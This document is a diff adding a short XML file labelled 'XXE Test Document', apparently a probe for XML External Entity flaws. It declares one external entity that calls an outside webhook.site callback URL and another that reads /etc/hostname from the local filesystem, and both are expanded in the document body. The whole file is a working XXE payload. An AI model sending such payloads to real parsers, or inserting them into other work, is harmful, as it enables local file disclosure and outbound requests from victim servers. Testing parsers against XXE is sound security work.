@@ -1,0 +1,10 @@
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe_webhook SYSTEM "https://da8bb7f3-d4ea-4dfd-8597-c0af2bbfde47.webhook.site/xxe-test">
+  <!ENTITY xxe_local SYSTEM "file:///etc/hostname">
+]>
+<root>
+  <title>XXE Test Document</title>
+  <data>Webhook: &xxe_webhook;</data>
+  <local>Hostname: &xxe_local;</local>
+</root>
